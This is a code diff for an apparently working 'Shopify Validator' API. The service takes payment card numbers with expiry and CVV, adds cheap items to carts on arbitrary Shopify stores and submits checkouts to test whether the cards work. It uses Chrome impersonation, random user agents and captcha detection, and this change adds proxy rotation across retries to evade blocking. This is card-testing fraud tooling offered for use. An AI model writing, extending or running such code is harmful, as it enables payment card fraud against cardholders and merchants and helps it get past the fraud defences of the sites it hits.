@@ -469,8 +469,6 @@ _cards_loaded_at: float  = 0.0
 
 
 def _get_fast_pool() -> LoggedSession:
-    """Shared curl_cffi session — warm TCP connections across all cards.
-    Per-request proxies are passed via kwargs. NEVER close this per card."""
     global _fast_pool
     if _fast_pool is None:
         _fast_pool = LoggedSession(AsyncSession(
@@ -504,7 +502,7 @@ async def lifespan(app: FastAPI):
             pass
 
 
-app = FastAPI(title="Shopify Validator", version="3.7.0", lifespan=lifespan)
+app = FastAPI(title="Shopify Validator", version="3.8.0", lifespan=lifespan)
 
 app.add_middleware(
     CORSMiddleware,
@@ -733,16 +731,9 @@ def _is_shopify_payments_gateway(pm: dict) -> bool:
     return False
 
 
-def _make_session(proxy_str: Optional[str]) -> tuple[LoggedSession, bool]:
-    proxy = _parse_proxy(proxy_str) if proxy_str else None
-    proxies = {"http": proxy, "https": proxy} if proxy else None
-    session = LoggedSession(AsyncSession(impersonate="chrome", timeout=REQUEST_TIMEOUT, proxies=proxies))
-    return session, True
-
-
 async def _fetch_products(
     base_url: str,
-    proxy_str: Optional[str] = None,
+    proxies_dict: Optional[dict] = None,
     max_price: float = MAX_PRICE,
 ) -> tuple[Optional[dict], list[dict], Optional[str]]:
     if not base_url.startswith("http"):
@@ -756,8 +747,6 @@ async def _fetch_products(
         return cached.get("product"), cached.get("candidates", []), cached.get("err")
 
     session = _get_fast_pool()
-    proxy_parsed = _parse_proxy(proxy_str) if proxy_str else None
-    proxies_dict = {"http": proxy_parsed, "https": proxy_parsed} if proxy_parsed else None
 
     try:
         all_variants: list[dict] = []
@@ -916,6 +905,7 @@ async def validate_card(
     site_url:   str,
     variant_id: Optional[str] = None,
     proxy_str:  Optional[str] = None,
+    proxy_list: Optional[list] = None,
     max_price:  Optional[float] = None,
 ) -> dict:
     t0       = time.time()
@@ -929,10 +919,10 @@ async def validate_card(
     site_url = unquote(site_url)
     ourl     = site_url if site_url.startswith("http") else f"https://{site_url}"
     hostname = urlparse(ourl).netloc
-    proxy    = _parse_proxy(proxy_str)
     ua       = random.choice(USER_AGENTS)
 
     FAST_TIMEOUT = 45.0
+    GET_RETRIES  = 3
 
     _path_lower = urlparse(ourl).path.lower()
     _m_cart = re.search(r'/cart/(\d+)[:](\d+)', _path_lower)
@@ -971,11 +961,17 @@ async def validate_card(
         }
 
     sem = _site_semaphores[hostname]
-
-    proxy_parsed = _parse_proxy(proxy_str) if proxy_str else None
-    proxies_dict = {"http": proxy_parsed, "https": proxy_parsed} if proxy_parsed else None
-
     session = _get_fast_pool()
+
+    def _resolve_proxies_for(attempt: int) -> Optional[dict]:
+        nonlocal proxy_str
+        if proxy_list and len(proxy_list) > 0:
+            p = proxy_list[attempt % len(proxy_list)]
+            proxy_str = p
+        parsed = _parse_proxy(proxy_str) if proxy_str else None
+        if not parsed:
+            return None
+        return {"http": parsed, "https": parsed}
 
     async with sem:
         try:
@@ -988,6 +984,8 @@ async def validate_card(
             state  = addr["zoneCode"]
             s_zip  = addr["postalCode"]
 
+            proxies_dict = _resolve_proxies_for(0)
+
             if is_cart_permalink:
                 variant_id    = permalink_variant_id
                 price         = "0.01"
@@ -996,7 +994,7 @@ async def validate_card(
                 cart_added = True
                 final_variant_id = variant_id
             else:
-                best, all_candidates, err = await _fetch_products(ourl, proxy_str)
+                best, all_candidates, err = await _fetch_products(ourl, proxies_dict)
 
                 if all_candidates:
                     candidates_under_max = [c for c in all_candidates if float(c.get("price", 999999)) <= effective_max_price]
@@ -1047,24 +1045,36 @@ async def validate_card(
                 "sec-ch-ua-platform": '"Windows"',
             }
 
+            cr = None
+            page_text = ""
+            checkout_url = ""
+
             if is_cart_permalink:
-                try:
-                    cr = await session.get(
-                        ourl,
-                        proxies=proxies_dict,
-                        allow_redirects=True,
-                        headers={**base_headers,
-                                 "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8"},
-                        timeout=FAST_TIMEOUT,
-                    )
-                    checkout_url = str(cr.url)
-                    page_text    = cr.text
-                except (asyncio.TimeoutError, RequestsError):
-                    return _r("TIMEOUT", message="Permalink GET timed out", is_site_error=True)
-                except Exception as ex:
-                    return _r(f"CHECKOUT_FAILED: {type(ex).__name__}",
-                              message=str(ex)[:100],
-                              is_site_error=True)
+                last_ex = None
+                for try_i in range(GET_RETRIES):
+                    proxies_dict = _resolve_proxies_for(try_i)
+                    try:
+                        cr = await session.get(
+                            ourl,
+                            proxies=proxies_dict,
+                            allow_redirects=True,
+                            headers={**base_headers,
+                                     "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8"},
+                            timeout=FAST_TIMEOUT,
+                        )
+                        checkout_url = str(cr.url)
+                        page_text    = cr.text
+                        if page_text and len(page_text) > 100:
+                            break
+                    except (asyncio.TimeoutError, RequestsError) as ex:
+                        last_ex = ex
+                        continue
+                    except Exception as ex:
+                        last_ex = ex
+                        continue
+
+                if not cr or not page_text:
+                    return _r("TIMEOUT", message="Permalink GET timed out after retries", is_site_error=True)
             else:
                 cart_added = False
                 for payload, ct in [
@@ -1090,23 +1100,31 @@ async def validate_card(
                 if not cart_added:
                     return _r("CART_FAILED", message="Could not add to cart", is_site_error=True)
 
-                try:
-                    cr = await session.post(
-                        f"https://{hostname}/checkout/",
-                        proxies=proxies_dict,
-                        allow_redirects=True,
-                        headers={**base_headers,
-                                 "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8"},
-                        timeout=FAST_TIMEOUT,
-                    )
-                    checkout_url = str(cr.url)
-                    page_text    = cr.text
-                except (asyncio.TimeoutError, RequestsError):
-                    return _r("TIMEOUT", message="Checkout timed out", is_site_error=True)
-                except Exception as ex:
-                    return _r(f"CHECKOUT_FAILED: {type(ex).__name__}",
-                              message=str(ex)[:100],
-                              is_site_error=True)
+                last_ex = None
+                for try_i in range(GET_RETRIES):
+                    proxies_dict = _resolve_proxies_for(try_i)
+                    try:
+                        cr = await session.post(
+                            f"https://{hostname}/checkout/",
+                            proxies=proxies_dict,
+                            allow_redirects=True,
+                            headers={**base_headers,
+                                     "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8"},
+                            timeout=FAST_TIMEOUT,
+                        )
+                        checkout_url = str(cr.url)
+                        page_text    = cr.text
+                        if page_text and len(page_text) > 100:
+                            break
+                    except (asyncio.TimeoutError, RequestsError) as ex:
+                        last_ex = ex
+                        continue
+                    except Exception as ex:
+                        last_ex = ex
+                        continue
+
+                if not cr or not page_text:
+                    return _r("TIMEOUT", message="Checkout timed out after retries", is_site_error=True)
 
             captcha_indicators = ('hcaptcha', 'recaptcha', 'turnstile',
                                   'cf-challenge', 'challenge-platform')
@@ -1905,6 +1923,7 @@ async def shopify_route(
     site:      str           = Query(..., description="Shopify store URL or cart permalink"),
     cc:        Optional[str] = Query(None, description="cc|mm|yy|cvv or cc|mm|yyyy|cvv"),
     proxy:     Optional[str] = Query(None, description="ip:port or ip:port:user:pass"),
+    proxies:   Optional[str] = Query(None, description="comma-separated proxy list for retries"),
     max_price: Optional[float] = Query(None, description="Max product price override"),
     key:       Optional[str] = Query(None, description="API key"),
 ):
@@ -1934,9 +1953,13 @@ async def shopify_route(
             )
         card = random.choice(cards)
 
+    proxy_list = None
+    if proxies:
+        proxy_list = [p.strip() for p in proxies.split(",") if p.strip()]
+
     result = await validate_card(
         card["cc"], card["month"], card["year"], card["cvv"],
-        site, proxy_str=proxy, max_price=max_price,
+        site, proxy_str=proxy, proxy_list=proxy_list, max_price=max_price,
     )
     _stats[f"response_{result.get('Response', 'UNKNOWN')}"] += 1
 
@@ -1948,6 +1971,7 @@ async def check_route(
     site:      str           = Query(..., description="Shopify store URL or cart permalink"),
     card:      Optional[str] = Query(None, description="cc|mm|yy|cvv or cc|mm|yyyy|cvv"),
     proxy:     Optional[str] = Query(None, description="ip:port or ip:port:user:pass"),
+    proxies:   Optional[str] = Query(None, description="comma-separated proxy list for retries"),
     max_price: Optional[float] = Query(None, description="Max product price override"),
     key:       Optional[str] = Query(None, description="API key"),
 ):
@@ -1980,9 +2004,13 @@ async def check_route(
     site = site.strip()
     ourl = site if site.startswith("http") else f"https://{site}"
 
+    proxy_list = None
+    if proxies:
+        proxy_list = [p.strip() for p in proxies.split(",") if p.strip()]
+
     result = await validate_card(
         parsed["cc"], parsed["month"], parsed["year"], parsed["cvv"],
-        ourl, proxy_str=proxy, max_price=max_price,
+        ourl, proxy_str=proxy, proxy_list=proxy_list, max_price=max_price,
     )
 
     response_code = result.get("Response", "")
@@ -2057,7 +2085,8 @@ if __name__ == "__main__":
     print(f"[API] MAX_PRICE                 -> ${MAX_PRICE:.2f}")
     print(f"[API] SITE_CONCURRENCY          -> {SITE_CONCURRENCY}")
     print(f"[API] Supports cart permalinks  -> YES")
-    print(f"[API] Fast timeouts             -> 45s per request")
+    print(f"[API] Fast timeouts             -> 45s/retry (3 attempts)")
     print(f"[API] Tokenization              -> retry with/without sig")
     print(f"[API] Shared session            -> YES (max_clients=200)")
+    print(f"[API] Permalink retry           -> YES (rotates proxy per attempt)")
     uvicorn.run(app, host="0.0.0.0", port=PORT, log_level="info")
